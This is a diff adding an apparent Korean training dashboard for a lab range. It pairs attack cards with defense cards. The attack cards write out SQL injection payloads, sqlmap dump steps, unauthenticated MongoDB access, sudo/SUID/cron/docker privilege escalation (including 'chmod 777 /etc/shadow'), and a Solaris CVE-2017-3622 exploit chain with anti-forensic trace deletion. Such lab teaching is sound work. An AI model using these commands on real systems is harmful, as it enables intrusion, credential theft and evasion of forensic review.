+            <div class="step"><span class="step-num r">3</span><span class="step-body">SSH 로그인 → 업로드된 파일 확인</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">gunzip → tar → 익스플로잇 실행</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">ftp</span><span class="cmd-desc">FTP 접속 및 업로드</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">ftp <span class="val">ubuntu-arena</span>
+> Name: <span class="val">&lt;user&gt;</span>
+> Password: <span class="val">&lt;pw&gt;</span>
+> put <span class="val">exp.tar.Z</span></div>
+              <div class="cmd-note">FTP 로그인 후 <b>put</b> 명령으로 파일 업로드. <b>quit</b>으로 종료.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">gunzip</span><span class="cmd-desc">압축 해제</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">gunzip <span class="val">exp.tar.Z</span></div>
+              <div class="cmd-note">.Z(compress) 또는 .gz(gzip) 압축을 해제한다.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">tar</span><span class="cmd-desc">아카이브 추출</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">tar <span class="opt">-xvf</span> <span class="val">exp.tar</span></div>
+              <div class="cmd-note"><b>-x</b>: 추출 &nbsp; <b>-v</b>: 자세히 &nbsp; <b>-f</b>: 파일 지정. exp.x, su.so.2 추출.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- sqli_login -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">💉 SQL Injection 로그인 우회</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1190</span><span class="kc-tag atk">T1078</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> 웹 로그인 폼에 <b>' OR 1=1 --</b> 같은 악성 SQL을 주입해 인증을 우회한다. WHERE 절이 항상 참이 되어 첫 번째 사용자(admin)로 로그인되고, DB 덤프에서 SSH 비밀번호를 획득한다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → 웹(80) + MySQL(3306) 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">curl → 로그인 폼 확인</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">curl -d "user=' OR 1=1 --" → 인증 우회</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">DB 덤프에서 SSH 비밀번호 획득 → SSH 접속</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">curl -d</span><span class="cmd-desc">SQL Injection POST</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">curl <span class="opt">-d</span> <span class="val">"user=' OR 1=1 --&amp;pass=x"</span> <span class="val">http://ubuntu-arena/login</span></div>
+              <div class="cmd-note"><b>-d</b>: POST 데이터 전송. <b>' OR 1=1 --</b>: 조건을 항상 참으로 만들고 나머지를 주석 처리.</div>
+              <div class="cmd-note">성공 시 로그인 성공 + 사용자 테이블 덤프가 출력된다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- sqli_union -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">💉 UNION SQL Injection (sqlmap)</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1190</span><span class="kc-tag atk">T1005</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> UNION SELECT를 원래 쿼리에 결합해 다른 테이블(users, passwords)의 데이터를 한 번에 추출한다. sqlmap이 컬럼 수 맞추기부터 데이터 덤프까지 자동화.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → 웹(80) + MySQL(3306) 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">curl → 검색 페이지 확인</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">sqlmap -u &lt;url&gt; --dbs → DB 목록 추출</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">sqlmap --dump → 사용자 테이블 덤프 → SSH 접속</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">sqlmap</span><span class="cmd-desc">SQL Injection 자동화</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax"><span class="kc-note">1단계: DB 목록</span>
+sqlmap <span class="opt">-u</span> <span class="val">"http://ubuntu-arena/search?q=test"</span> <span class="opt">--dbs</span>
+
+<span class="kc-note">2단계: 테이블 목록</span>
+sqlmap <span class="opt">-u</span> <span class="val">"http://ubuntu-arena/search?q=test"</span> <span class="opt">-D</span> <span class="val">&lt;db&gt;</span> <span class="opt">--tables</span>
+
+<span class="kc-note">3단계: 데이터 덤프</span>
+sqlmap <span class="opt">-u</span> <span class="val">"http://ubuntu-arena/search?q=test"</span> <span class="opt">-D</span> <span class="val">&lt;db&gt;</span> <span class="opt">-T</span> <span class="val">&lt;table&gt;</span> <span class="opt">--dump</span></div>
+              <div class="cmd-note"><b>-u</b>: 취약 URL &nbsp; <b>--dbs</b>: DB 목록 &nbsp; <b>-D</b>: DB 선택 &nbsp; <b>--tables</b>: 테이블 목록 &nbsp; <b>-T</b>: 테이블 선택 &nbsp; <b>--dump</b>: 데이터 추출</div>
+              <div class="cmd-note">sqlmap은 UNION query injectable 여부를 자동 판단하고 컬럼 수를 맞춘다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- nosql_noauth -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">🍃 NoSQL 무인증 침투</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1190</span><span class="kc-tag atk">T1005</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> MongoDB의 기본 설치는 인증이 꺼져 있다(NoAuth). 네트워크에서 접근만 되면 모든 데이터를 읽고 쓸 수 있다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → MongoDB(27017) 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">mongo --host &lt;IP&gt; → 인증 없이 접속</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">show dbs → use admin → db.users.find()</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">SSH 비밀번호 획득 → SSH 접속</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">mongo / mongosh</span><span class="cmd-desc">MongoDB 접속</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">mongo <span class="opt">--host</span> <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">인증 없이 접속 성공 시 MongoDB shell이 열린다.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">MongoDB 명령</span><span class="cmd-desc">데이터 추출</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">show dbs
+use <span class="val">admin</span>
+show collections
+db.users.find()</div>
+              <div class="cmd-note"><b>show dbs</b>: DB 목록 &nbsp; <b>use</b>: DB 선택 &nbsp; <b>show collections</b>: 컬렉션 목록 &nbsp; <b>db.users.find()</b>: 사용자 데이터 조회</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+    </div><!-- /redExt -->
+
+    <!-- ── 내부 권한 상승 ── -->
+    <div class="tab-panel" id="redInt">
+
+      <!-- sudo ALL -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">(ALL) sudo</span><span class="kc-tags"><span class="kc-tag atk">T1548.003</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> NOPASSWD: ALL 규칙이 설정된 계정은 비밀번호 없이 모든 명령을 root로 실행할 수 있다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">sudo -l → NOPASSWD: ALL 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">sudo cat /root/flag.txt</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">sudo</span><span class="cmd-desc">권한 확인 및 실행</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">sudo <span class="opt">-l</span>
+sudo cat <span class="val">/root/flag.txt</span></div>
+              <div class="cmd-note"><b>-l</b>: 현재 사용자의 sudo 규칙 확인. ALL이면 모든 명령 가능.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- cat -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">root로 쓰는 cat</span><span class="kc-tags"><span class="kc-tag atk">T1548.003</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> sudo 규칙에 /bin/cat만 허용되어 있어도, root 권한으로 모든 파일을 읽을 수 있다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">sudo -l → /bin/cat 허용 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">sudo cat /root/flag.txt</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">sudo cat</span><span class="cmd-desc">파일 읽기</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">sudo <span class="opt">-l</span>
+sudo cat <span class="val">/root/flag.txt</span></div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- perm -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">느슨한 파일 권한</span><span class="kc-tags"><span class="kc-tag atk">T1222</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> 민감한 파일이 전체 읽기(others: r--)로 설정되어 있으면 권한 상승 없이도 직접 읽을 수 있다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">ls -la /root/ → 전체 읽기 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">cat /root/flag.txt (권한 상승 불필요)</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">ls / cat</span><span class="cmd-desc">권한 확인 및 읽기</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">ls <span class="opt">-la</span> <span class="val">/root/</span>
+cat <span class="val">/root/flag.txt</span></div>
+              <div class="cmd-note"><b>-la</b>: 숨김 파일 포함 상세 목록. 권한 문자열에서 others 부분 확인.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- suid -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">SUID 바이너리</span><span class="kc-tags"><span class="kc-tag atk">T1548.001</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> SUID 비트가 설정된 프로그램은 소유자(root) 권한으로 실행된다. 커스텀 SUID 바이너리가 파일 읽기 기능을 제공하면 root 파일을 읽을 수 있다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">find / -perm -4000 → SUID 바이너리 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">/usr/local/bin/viewer /root/flag.txt</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">find / viewer</span><span class="cmd-desc">SUID 탐색 및 악용</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">find / <span class="opt">-perm</span> <span class="val">-4000</span> 2>/dev/null
+<span class="val">/usr/local/bin/viewer</span> <span class="val">/root/flag.txt</span></div>
+              <div class="cmd-note"><b>-perm -4000</b>: SUID 비트가 설정된 파일 검색. linpeas/linenum도 자동 탐지.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- cron -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">Cron job 악용</span><span class="kc-tags"><span class="kc-tag atk">T1053.003</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> root cron이 실행하는 스크립트를 일반 사용자가 쓸 수 있으면, 스크립트에 명령을 주입해 root 권한으로 실행시킬 수 있다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">crontab -l → root cron 스크립트 확인</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">스크립트에 명령 주입 (echo "cp /root/flag.txt /tmp/" >> script.sh)</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">cron 실행 대기 → cat /tmp/flag.txt</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">crontab / echo</span><span class="cmd-desc">cron 확인 및 주입</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">crontab <span class="opt">-l</span>
+echo <span class="val">"cp /root/flag.txt /tmp/flag.txt"</span> >> <span class="val">&lt;script.sh&gt;</span>
+cat <span class="val">/tmp/flag.txt</span></div>
+              <div class="cmd-note"><b>crontab -l</b>: 현재 사용자(또는 cron 그룹)의 cron 작업 확인.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- cronrw -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">⏰ Cron 지속성</span><span class="kc-tags"><span class="kc-tag atk">T1053.003</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> root cron이 실행하는 스크립트가 세계 쓰기 가능(world-writable)이면 누구나 root 명령을 주입해 /etc/shadow 접근 등 지속적 권한을 확보할 수 있다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">find / -perm -002 → world-writable 파일 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">crontab -l → rootrun.sh 확인</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">echo "chmod 777 /etc/shadow" >> rootrun.sh</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">cron 실행 대기 → cat /etc/shadow</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">find / echo / cat</span><span class="cmd-desc">쓰기 가능 파일 탐색 및 주입</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">find / <span class="opt">-perm</span> <span class="val">-002</span> 2>/dev/null
+crontab <span class="opt">-l</span>
+echo <span class="val">"chmod 777 /etc/shadow"</span> >> <span class="val">rootrun.sh</span>
+cat <span class="val">/etc/shadow</span></div>
+              <div class="cmd-note"><b>-perm -002</b>: world-writable(others가 쓸 수 있는) 파일 검색.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- docker -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">🐳 Docker 탈출</span><span class="kc-tags"><span class="kc-tag atk">T1611</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> docker 그룹에 속하면 호스트의 아무 디렉터리를 컨테이너에 마운트해 root 파일을 읽을 수 있다. 사실상 root와 동등한 권한.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">id → docker 그룹 확인</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">docker run -v /root:/mnt alpine cat /mnt/flag.txt</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">docker</span><span class="cmd-desc">컨테이너 볼륨 마운트</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">id
+docker run <span class="opt">-v</span> <span class="val">/root:/mnt</span> <span class="val">alpine</span> cat <span class="val">/mnt/flag.txt</span></div>
+              <div class="cmd-note"><b>-v</b>: 호스트 경로를 컨테이너에 마운트. <b>alpine</b>: 경량 리눅스 이미지.</div>
+              <div class="cmd-note">다른 명령: <b>docker ps</b> (컨테이너 목록), <b>docker images</b> (이미지 목록)</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- solaris -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">☀️ Solaris CDE <small style="color:var(--red)">(극상)</small></span><span class="kc-tags"><span class="kc-tag atk">T1068</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> CVE-2017-3622 — Solaris CDE dtappgather의 디렉터리 순회 취약점. SUID root 바이너리를 악용해 su.so.2 공유 라이브러리를 덮어쓰고 root 쉘을 획득한다. 안티포렌식 기능 내장.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">Desktop에서 exp.tar.Z 확인</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">gunzip exp.tar.Z → tar -xvf exp.tar</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">mv su.so.2.1011x su.so.2</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">AT=1 ./exp.x → dtappgather 취약점 → root 쉘</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">gunzip / tar / mv / exp.x</span><span class="cmd-desc">Solaris 익스플로잇 체인</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">gunzip <span class="val">exp.tar.Z</span>
+tar <span class="opt">-xvf</span> <span class="val">exp.tar</span>
+mv <span class="val">su.so.2.1011x</span> <span class="val">su.so.2</span>
+AT=1 ./<span class="val">exp.x</span></div>
+              <div class="cmd-note"><b>AT=1</b>: anti-forensic 모드 활성화. 익스플로잇 실행 후 흔적을 자동 삭제.</div>
+              <div class="cmd-note">su.so.2를 정확한 이름으로 변경해야 익스플로잇이 작동한다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- mysql_udf -->
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">🗄️ MySQL UDF 권한 상승</span><span class="kc-tags"><span class="kc-tag atk">T1505.001</span></span></summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> DB 설정 파일에서 root 비밀번호를 발견하고, DBA 권한으로 UDF(User Defined Function)를 생성해 sys_exec()로 OS 명령을 실행한다. DB 침투 8단계의 정점.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">cat /etc/mysql/app.cnf → DB root 비밀번호 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">mysql -u root -p → DBA 접속</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">SHOW GRANTS → ALL PRIVILEGES 확인</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">CREATE FUNCTION sys_exec → UDF 생성</span></div>
+            <div class="step"><span class="step-num r">5</span><span class="step-body">SELECT sys_exec('chmod 777 /root/flag.txt')</span></div>
+            <div class="step"><span class="step-num r">6</span><span class="step-body">exit → cat /root/flag.txt</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어</h4>
+            <details class="cmd-block" open><summary class="cmd-header"><span class="cmd-name">mysql</span><span class="cmd-desc">MySQL 접속 및 UDF 생성</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">cat <span class="val">/etc/mysql/app.cnf</span>
+mysql <span class="opt">-u</span> <span class="val">root</span> <span class="opt">-p</span><span class="val">&lt;password&gt;</span>
+
+SHOW GRANTS;
+SHOW DATABASES;
+USE <span class="val">&lt;db&gt;</span>;
+SHOW TABLES;
+SELECT * FROM <span class="val">users</span>;
+SHOW VARIABLES LIKE <span class="val">'plugin_dir'</span>;
+
+CREATE FUNCTION <span class="val">sys_exec</span> RETURNS INTEGER SONAME <span class="val">'lib_mysqludf_sys.so'</span>;
+SELECT sys_exec(<span class="val">'chmod 777 /root/flag.txt'</span>);
+exit</div>
+              <div class="cmd-note"><b>-u</b>: 사용자 &nbsp; <b>-p</b>: 비밀번호 (공백 없이 붙여 쓰기 또는 프롬프트)</div>
+              <div class="cmd-note">UDF는 plugin_dir에 .so 파일을 생성해 OS 명령 실행을 가능하게 한다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+    </div><!-- /redInt -->
+  </div><!-- /panelRed -->
+
+  <!-- ═══════════════════ 방패 (BLUE) ═══════════════════ -->
+  <div class="tab-panel" id="panelBlue">
+    <div class="sub-tabs">
+      <button class="sub-tab on" data-sub="ext">🌐 외부 공격 방어 (11)</button>
+      <button class="sub-tab" data-sub="int">⬆️ 내부 권한 상승 방어 (9)</button>
+    </div>
+
+    <!-- ── 외부 공격 방어 ── -->
+    <div class="tab-panel show" id="blueExt">
+
+      <details class="kc-card" open>
+        <summary class="kc-head"><span class="kc-nm">🌐 사용자 열거 방어</span></summary>
+        <div class="kc-body">
+          <div class="def-section"><h4>🛡️ 방어 대책</h4>
+            <ul class="def-list">
+              <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>웹 에러 메시지 통일</b> — 존재하는 계정이든 아니든 같은 메시지를 반환해 열거를 불가능하게 한다.</span></li>
+              <li class="def-item"><span class="def-icon">⏱️</span><span class="def-text"><b>로그인 시도 속도 제한 + 계정 잠금</b> — 연속 실패 시 계정/IP를 일시 차단한다.</span></li>
+              <li class="def-item"><span class="def-icon">🧱</span><span class="def-text"><b>WAF 도입</b> — nikto/스캐너 시그니처를 차단한다.</span></li>
+              <li class="def-item"><span class="def-icon">🔐</span><span class="def-text"><b>불필요한 사용자 정보 페이지 비공개</b> — 직원 목록, 계정 존재 여부를 노출하지 않는다.</span></li>
+            </ul>
+          </div>
+          <div class="atk-ref"><h4>MITRE ATT&CK</h4>
+            <div class="atk-row"><span class="atk-id">T1595</span><span class="atk-nm">능동 스캔</span><span class="atk-ds">— 포트·서비스를 훑어 공격 표면을 찾는다</span></div>
+            <div class="atk-row"><span class="atk-id">T1589</span><span class="atk-nm">피해자 정보 수집</span><span class="atk-ds">— 직원·계정 정보를 알아낸다</span></div>
+            <div class="atk-row"><span class="atk-id">T1078.001</span><span class="atk-nm">기본/유출 계정</span><span class="atk-ds">— 기본 비번이나 유출된 자격증명으로 접속</span></div>
+          </div>
+        </div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">🔑 비밀번호 크랙 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔑</span><span class="def-text"><b>SSH 키 인증 전환</b> — 비밀번호 로그인 비활성화.</span></li>
+          <li class="def-item"><span class="def-icon">🚫</span><span class="def-text"><b>fail2ban</b> — 연속 실패 IP 자동 차단.</span></li>
+          <li class="def-item"><span class="def-icon">📱</span><span class="def-text"><b>MFA 적용</b> — 비밀번호만으로는 접근 불가.</span></li>
+          <li class="def-item"><span class="def-icon">💪</span><span class="def-text"><b>강한 비밀번호 정책 강제</b> — 사전 대입에 저항.</span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">🐛 취약점 스캔 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔄</span><span class="def-text"><b>웹 애플리케이션 패치 최신 유지</b></span></li>
+          <li class="def-item"><span class="def-icon">🧱</span><span class="def-text"><b>WAF로 알려진 익스플로잇 차단</b></span></li>
+          <li class="def-item"><span class="def-icon">🗑️</span><span class="def-text"><b>불필요한 엔드포인트 제거</b></span></li>
+          <li class="def-item"><span class="def-icon">🛡️</span><span class="def-text"><b>보안 헤더(CSP, HSTS) 적용</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">📂 경로 탐색 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🚫</span><span class="def-text"><b>디렉터리 인덱싱 차단</b></span></li>
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>민감 파일(.env, .git) 접근 제한</b></span></li>
+          <li class="def-item"><span class="def-icon">🗑️</span><span class="def-text"><b>불필요한 백업 파일 웹 루트에서 제거</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>웹 서버 접근 로그 모니터링</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">📡 SNMP 열거 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔄</span><span class="def-text"><b>SNMPv3 인증 전환</b> — v1/v2c의 community string은 평문.</span></li>
+          <li class="def-item"><span class="def-icon">🔑</span><span class="def-text"><b>community string을 public에서 변경</b></span></li>
+          <li class="def-item"><span class="def-icon">🧱</span><span class="def-text"><b>161/udp 방화벽으로 내부망만 허용</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>SNMP 접근 로그 모니터링</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">🖥️ X11 첩보 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>xhost -</b> — 모든 외부 접근 차단 (필수)</span></li>
+          <li class="def-item"><span class="def-icon">🔑</span><span class="def-text"><b>MIT-MAGIC-COOKIE 인증 활성화</b></span></li>
+          <li class="def-item"><span class="def-icon">🧱</span><span class="def-text"><b>X11 포트(6000) 방화벽 차단</b></span></li>
+          <li class="def-item"><span class="def-icon">🔄</span><span class="def-text"><b>VNC/RDP 등 암호화된 대안 사용</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">💾 NFS 탐색 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>NFS 공유 범위 최소화</b> — 특정 IP만 허용.</span></li>
+          <li class="def-item"><span class="def-icon">🛡️</span><span class="def-text"><b>root_squash 옵션 적용</b> — 원격 root를 nobody로 매핑.</span></li>
+          <li class="def-item"><span class="def-icon">🗑️</span><span class="def-text"><b>민감 파일 NFS 공유에서 제외</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>NFS 접근 로그 모니터링</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">📤 FTP 업로드 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔄</span><span class="def-text"><b>FTP 비활성화 → SFTP/SCP 사용</b></span></li>
+          <li class="def-item"><span class="def-icon">🚫</span><span class="def-text"><b>업로드 디렉터리 실행 권한 제거 (noexec)</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>파일 무결성 모니터링 (AIDE/Tripwire)</b></span></li>
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>익명 FTP 접근 차단</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">💉 SQLi 로그인 우회 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🛡️</span><span class="def-text"><b>Prepared Statement(매개변수 바인딩) 적용</b> — SQL Injection의 근본 대책.</span></li>
+          <li class="def-item"><span class="def-icon">🧱</span><span class="def-text"><b>WAF — SQLi 시그니처 차단</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>로그인 실패 로그 모니터링 + 속도 제한</b></span></li>
+          <li class="def-item"><span class="def-icon">🔑</span><span class="def-text"><b>DB 비밀번호 해시 저장 (bcrypt/argon2)</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">💉 UNION SQLi 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🛡️</span><span class="def-text"><b>Prepared Statement + ORM 사용</b></span></li>
+          <li class="def-item"><span class="def-icon">🧱</span><span class="def-text"><b>sqlmap 등 자동화 도구 시그니처 탐지</b></span></li>
+          <li class="def-item"><span class="def-icon">🧱</span><span class="def-text"><b>웹 애플리케이션 방화벽(WAF) 도입</b></span></li>
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>DB 계정 최소 권한 (SELECT만, UNION 제한)</b></span></li>
+        </ul></div></div>
+      </details>
+
